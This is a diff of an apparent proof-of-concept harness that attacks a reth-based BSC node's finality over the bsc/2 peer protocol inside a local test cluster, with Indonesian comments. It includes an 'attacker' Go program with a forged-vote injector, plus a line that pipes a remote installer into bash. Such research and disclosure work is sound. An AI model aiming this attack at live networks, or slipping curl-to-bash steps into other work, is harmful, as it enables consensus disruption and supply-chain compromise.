@@ -77,7 +77,7 @@ go version | tee -a "$OUT/toolchain.log" >/dev/null || { echo "FATAL: go tidak t
 # Foundry (reset_genesis: forge install/build) — install jika absen
 if ! command -v forge >/dev/null; then
   echo "    forge tidak ada — menginstall foundry (beberapa menit)..."
-  curl -L https://foundry.paradigm.dev 2>/dev/null | bash >>"$OUT/toolchain.log" 2>&1 || true
+  curl -L https://foundry.paradigm.xyz 2>/dev/null | bash >>"$OUT/toolchain.log" 2>&1 || true
   command -v foundryup >/dev/null && foundryup >>"$OUT/toolchain.log" 2>&1 || true
 fi
 command -v forge >/dev/null || { echo "FATAL: forge tidak tersedia setelah bootstrap — lihat $OUT/toolchain.log"; exit 1; }
@@ -179,7 +179,7 @@ type capPacket struct {                          // RLP [version, extra] — par
     Extra           []byte
 }
 type forkID struct { // paritas RLP forkid.ID (EIP-2124): [Hash 32B, Next uint64]
-    Hash [32]byte
+    Hash [4]byte
     Next uint64
 }
 type ethStatus struct { // eth/68 status
@@ -521,7 +521,10 @@ func main() {
     }
     pub := crypto.FromECDSAPub(&key.PublicKey)[1:]
     enode := fmt.Sprintf("enode://%s@%s:%d", hex.EncodeToString(pub), advertise, port)
-    log.Warn("ATTACKER ENODE", "enode", enode)
+    fmt.Println("ATTACKER STARTED")
+    log.Root().SetHandler(log.StreamHandler(os.Stderr, log.TerminalFormat(false)))
+    fmt.Println("ENODE:", enode)
+    fmt.Println("ENODE:", enode)
 
     inj := &injector{
         forgedAttack:  map[[48]byte]bool{},
@@ -543,9 +546,9 @@ func main() {
     defer srv.Stop()
 
     if !ensureArmed(rpc, enode, inj, 40*time.Second) {
-        log.Crit("bsc/2 session tidak terbentuk — cek VICTIM_RPC / ADVERTISE_IP / port")
+        fmt.Println("FAILED: bsc/2 session tidak terbentuk — cek VICTIM_RPC / ADVERTISE_IP / port"); os.Exit(1)
     }
-    log.Warn("bsc/2 session ARMED", "quorum", quorum)
+    fmt.Println("ARMED:", quorum)
 
     log.Warn("=== FASE 1: OBSERVE (normal flow — LOGIC_GATE_4) ===")
     obs, _, _ := watchHeads(rpc, observeHeads, false, 0, false, inj, "observe")
@@ -637,6 +640,45 @@ if [ ! -d "$DEPLOY_DIR" ]; then
     || { echo "FATAL: clone node-deploy gagal"; exit 1; }
 fi
 
+# --- Genesis surgery: samakan konstruktor header genesis geth <-> reth ---
+# reth menyertakan field post-merge di header genesis; geth meng-omit.
+# Suntik nilai field + aktifkan fork di genesis ts -> header identik -> hash identik.
+ensure_genesis_surgery() {
+  [ -f "$DEPLOY_DIR/bsc_cluster.sh" ] || return 0
+  cat > "$DEPLOY_DIR/genesis_surgery.py" <<'SURGEOF'
+import json, os, re, sys, time
+p = sys.argv[1]
+deploy = os.path.dirname(os.path.dirname(os.path.abspath(p)))
+g = json.load(open(p)); cfg = g.setdefault("config", {})
+ft = None
+try:
+    m = re.search(r"passedHardforkTime\s+(\d+)",
+                  open(os.path.join(deploy, ".local/node0/hardforkTime.txt")).read())
+    if m: ft = int(m.group(1))
+except Exception:
+    pass
+if ft is None: ft = int(time.time()) + 40
+for k in list(cfg.keys()):
+    if k.endswith("Time"):
+        cfg[k] = ft + 10 if k == "pasteurTime" else ft
+json.dump(g, open(p, "w"), indent=2)
+open(os.path.join(deploy, ".genesis-surgery-v5only"), "w").write(str(ft))
+print("[genesis_surgery v5only] ft=%d" % ft)
+
+SURGEOF
+  if ! grep -q "patch_genesis_for_reth" "$DEPLOY_DIR/bsc_cluster.sh"; then
+    python3 - "$DEPLOY_DIR/bsc_cluster.sh" <<'INJEOF'
+import sys, pathlib
+p = pathlib.Path(sys.argv[1]); s = p.read_text()
+wrapper = 'function patch_genesis_for_reth() {\n    python3 "${workspace}/genesis_surgery.py" "${workspace}/genesis/genesis.json"\n}\n'
+s = s.replace("sleepAfterStart=10", "sleepAfterStart=10\n" + wrapper, 1)
+s = s.replace("    prepare_config\n", "    prepare_config\n    patch_genesis_for_reth\n", 1)
+p.write_text(s)
+print("[surgery] wrapper ter-inject ke bsc_cluster.sh (after prepare_config, before initNetwork)")
+INJEOF
+  fi
+}
+
 # Auto-fix node-deploy (idempotent — clone baru membawa balik bug upstream):
 fix_node_deploy() {
   [ -f "$DEPLOY_DIR/bsc_cluster.sh" ] || return 0
@@ -650,12 +692,13 @@ fix_node_deploy() {
   fi
 }
 fix_node_deploy
+ensure_genesis_surgery
 
 echo "[2/9] node-deploy: install deps + build create-validator..."
 ( pip3 install -r "$DEPLOY_DIR/requirements.txt" ) >"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: pip3 install gagal — lihat $OUT/deploy-prereq.log"
 ( cd "$DEPLOY_DIR/create-validator" && go build ) >>"$OUT/deploy-prereq.log" 2>&1 || echo "    WARN: build create-validator gagal (non-fatal)"
 
-if [ -z "${CLUSTER_RESET:-}" ] && pgrep -f "node-deploy/.local/node" >/dev/null 2>&1 && [ -f "$DEPLOY_DIR/genesis/genesis.json" ]; then
+if [ -z "${CLUSTER_RESET:-}" ] && pgrep -f "node-deploy/.local/node" >/dev/null 2>&1 && [ -f "$DEPLOY_DIR/genesis/genesis.json" ] && [ -f "$DEPLOY_DIR/.genesis-surgery-v5only" ]; then
   echo "    Validator cluster sudah berjalan + genesis ada — SKIP reset (force ulang: CLUSTER_RESET=1)"
 else
   echo "    bsc_cluster.sh reset — genesis + build geth + start 3 validator (15-40 menit pertama kali)..."
@@ -666,7 +709,19 @@ fi
 # ---------------------------------------------------------------- [3/9] discovery adaptif
 echo "[3/9] Discovery: genesis + enode validator + quorum..."
 collect_enodes() {
-  grep -rhoE "enode://[0-9a-f]{128}@[^ \"']+" "$DEPLOY_DIR"/.local/node*/bsc*.log 2>/dev/null | sort -u
+  # (1) StaticNodes config.toml — nodekey fix di keys/ => enode stabil lintas reset
+  local found
+  found=$(grep -rhoE "enode://[0-9a-f]{128}@[0-9.]+:[0-9]+" \
+    "$DEPLOY_DIR"/.local/node*/config.toml 2>/dev/null | sort -u)
+  [ -n "$found" ] && { echo "$found"; return 0; }
+  # (2) fallback: RPC admin_nodeInfo (validator hidup)
+  local p e
+  for p in 8545 8547 8549; do
+    e=$(curl -s -m 2 -X POST -H 'Content-Type: application/json' \
+      --data '{"jsonrpc":"2.0","method":"admin_nodeInfo","params":[],"id":1}' \
+      "http://127.0.0.1:$p" 2>/dev/null | jq -r '.result.enode // empty' 2>/dev/null)
+    [ -n "$e" ] && echo "$e"
+  done | sort -u
 }
 GENESIS_JSON="${GENESIS_JSON:-}"
 ENODES=()
@@ -723,7 +778,7 @@ if [ -n "$RETH_BIN" ]; then
   echo "    mode host-binary: $RETH_BIN"
   RUST_LOG="$RUST_LOG_VAL" nohup "$RETH_BIN" node \
     --chain "$GENESIS_JSON" --datadir "$VICTIM_DATA" \
-    --port 30403 --nat none \
+    --port 30403 --discovery.port 30404 --nat none \
     --http --http.addr 127.0.0.1 --http.port "$VICTIM_RPC_PORT" \
     --http.api eth,net,web3,admin \
     "${TRUSTED[@]}" >"$OUT/victim.log" 2>&1 &
@@ -745,7 +800,7 @@ else
     -e RUST_LOG="$RUST_LOG_VAL" \
     "$VICTIM_IMAGE" node \
       --chain /genesis.json --datadir /data \
-      --port 30403 --nat none \
+      --port 30403 --discovery.port 30404 --nat none \
       --http --http.addr 0.0.0.0 --http.port "$VICTIM_RPC_PORT" \
       --http.api eth,net,web3,admin \
       "${TRUSTED[@]}" >/dev/null \
@@ -763,14 +818,25 @@ for i in $(seq 1 240); do
   fi
   sleep 2
 done
-[ "$V" -ge 3 ] 2>/dev/null || { echo "FATAL: victim tidak sinkron (blok=$V). Tail log:"; tail -30 "$OUT/victim.log"; exit 1; }
+[ "$V" -ge 3 ] 2>/dev/null || {
+  echo "FATAL: victim tidak sinkron (blok=$V)."
+  echo "--- victim log:"
+  if [ -n "$VICTIM_PID" ] && [ -f "$OUT/victim.log" ]; then tail -40 "$OUT/victim.log"
+  else docker logs "$VICTIM_CTR" 2>&1 | tail -40; fi
+  echo "--- net_peerCount:"
+  rpc_raw '{"jsonrpc":"2.0","method":"net_peerCount","params":[],"id":1}' "$VICTIM_RPC"; echo
+  echo "--- genesis hash victim vs miner(8545):"
+  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "$VICTIM_RPC" | jq -r '.result.hash // "null"'
+  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "http://127.0.0.1:8545" | jq -r '.result.hash // "null"'
+  exit 1
+}
 echo "    victim di blok $V"
 
 # ---------------------------------------------------------------- [6/9] CHECKPOINT-1: finality organik
 echo "[6/9] CHECKPOINT-1: verifikasi finality organik bergerak (normal flow)..."
 F_PRE=$(jnum "$VICTIM_RPC" finalized)
 F_POST=$F_PRE
-for i in $(seq 1 90); do
+for i in $(seq 1 300); do
   F_POST=$(jnum "$VICTIM_RPC" finalized)
   [ "$F_POST" -gt "$F_PRE" ] 2>/dev/null && break
   sleep 1
